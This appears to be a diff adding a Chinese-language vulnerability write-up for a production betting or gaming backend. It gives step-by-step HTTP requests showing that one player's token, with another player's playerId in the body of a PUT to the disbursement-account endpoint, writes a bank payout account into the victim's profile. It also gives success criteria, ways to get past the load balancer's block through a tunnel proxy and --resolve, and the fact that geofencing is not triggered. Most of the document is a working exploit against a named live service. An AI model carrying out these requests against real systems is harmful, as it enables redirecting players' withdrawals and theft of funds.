@@ -1,0 +1,97 @@
+# Rubyscion 生产后端 PUT /player/disbursement/account playerId 批量赋值越权写
+
+目标：https://api.production.rubyscion.tech （build 1.0.0-15590，Fastify + Prisma）
+必带请求头：Site-Domain: play.peakplay.com
+直连需 --resolve api.production.rubyscion.tech:443:44.218.186.57（平台代理出口会被 ALB 403）
+
+## 原理
+- 鉴权只校验 Bearer 合法；PUT 的 Prisma upsert 以 token UUID 之外的数据为准，
+  请求体 playerId 被原样带入 create/update → 归属键由攻击者控制。
+- 无字段级校验（type/账号字段任意值），且该写路由不触发 Xpoint 地理围栏（无 401 challenge）。
+- 影响：为任意已注册玩家代建/改写出金银行账户（资金重定向前置条件）。
+
+## 0) 拿 Firebase 玩家 apiKey（零鉴权）
+GET /player/session/authconfig?userType=player HTTP/1.1
+Host: api.production.rubyscion.tech
+Site-Domain: play.peakplay.com
+
+→ 200 {"firebaseConfig":{"apiKey":"<FIREBASE_WEB_APIKEY>","projectId":"scion-firebase-prod-players"}}
+（确认 enabledProviders 含 email/password）
+
+## 1) 造两个玩家会话 A（攻击者）/ B（受害者）
+### 1a. Firebase 自助注册
+POST https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=<FIREBASE_WEB_APIKEY>
+Content-Type: application/json
+
+{"email":"<a@example.com>","password":"<随机强口令>","returnSecureToken":true}
+→ 200，取 idToken（B 同理再注册一个）
+
+### 1b. 玩家注册
+POST /player/account/register HTTP/1.1
+Host: api.production.rubyscion.tech
+Site-Domain: play.peakplay.com
+Content-Type: application/json
+
+{"authKey":"<idToken>","name":"QA A"}
+→ 201 {"accountCreated":true}
+
+### 1c. 开会话换 Bearer
+POST /player/session/open HTTP/1.1
+Host: api.production.rubyscion.tech
+Site-Domain: play.peakplay.com
+Content-Type: application/json
+
+{"authenticationMethod":"firebase","firebaseToken":"<idToken>","userType":"player","apiKey":"<FIREBASE_WEB_APIKEY>"}
+→ 200 {"sessionToken":"<A_BEARER>"}   # B 同理得 <B_BEARER>
+（实测 userUUID A=18783337-0517-4eaf-bc1a-eb64b8dbed14 / B=24f94b32-0002-411e-8902-f472543918cd）
+
+## 2) 基线：A 名下无出金账户
+GET /player/disbursement/account HTTP/1.1
+Host: api.production.rubyscion.tech
+Site-Domain: play.peakplay.com
+Authorization: Bearer <A_BEARER>
+
+→ 200，响应体长度 0
+
+## 3) 越权写：A 的 Bearer + body 里塞 B 的 playerId
+PUT /player/disbursement/account HTTP/1.1
+Host: api.production.rubyscion.tech
+Site-Domain: play.peakplay.com
+Authorization: Bearer <A_BEARER>
+Content-Type: application/json
+
+{"name":"QA-A-PROD","routerNumber":"021000021","accountNumber":"1234567890","type":"CHECKING","playerId":"24f94b32-0002-411e-8902-f472543918cd"}
+
+→ 200 {"name":"QA-A-PROD","routerNumber":"*****-*****-00021","accountNumber":"*****-*****-67890","type":"CHECKING"}
+判据1：200 且无 401 geolocation challenge = 写入被受理、无围栏。
+
+## 4) 回读坐实：B 自己的 Bearer 读到攻击者写入的账户
+GET /player/disbursement/account HTTP/1.1
+Host: api.production.rubyscion.tech
+Site-Domain: play.peakplay.com
+Authorization: Bearer <B_BEARER>
+
+→ 200 {"name":"QA-A-PROD","routerNumber":"*****-*****-00021","accountNumber":"*****-*****-67890","type":"CHECKING"}
+判据2：受害者会话回读到攻击者写入内容 = 跨玩家越权写（IDOR/BOLA）成立。
+
+## 5) 排除残留：A 自己仍为空
+GET /player/disbursement/account   （Authorization: Bearer <A_BEARER>）
+→ 200 LEN 0
+判据3：记录不在攻击者名下，确认是按 body playerId 落库而非自身 upsert。
+
+## 失败常见原因 / 证伪信号
+- 缺 Site-Domain: play.peakplay.com → 打到错误站点路由（404/403）。
+- 走平台代理出口直连 → AWS ALB 403；换非 DC 出口 + --proxytunnel + --resolve。
+- playerId 非合法 UUID → 400 或被忽略，看不出效果。
+- 受害 UUID 非真实注册玩家 → 外键/约束错误，而不是静默代建。
+- 已修复的表现：外部 playerId 的 PUT 返回 4xx，或 B 的 GET 仍为空/仍为自己原账户。
+
+## 实测环境
+2026-11-06 19:04–19:05 UTC，本机 macOS curl，经 116.196.150.180:17981 CONNECT 隧道，
+--resolve api.production.rubyscion.tech:443:44.218.186.57，两个自建生产玩家（A/B）。
+原始回显留档：data/tasks/36/i11952（st_A.txt / st_B.txt / probe 记录）。
+
+## 关联
+- 同路由另一环境：KB id 716（api.peakplay.com / 44.206.54.23，Host 头路由），
+  那一条只证明“攻击者自有 GET 变空”，本条补上受害者侧回读。
+- 同产品 staging 玩家自助注册链：KB id 862/707。
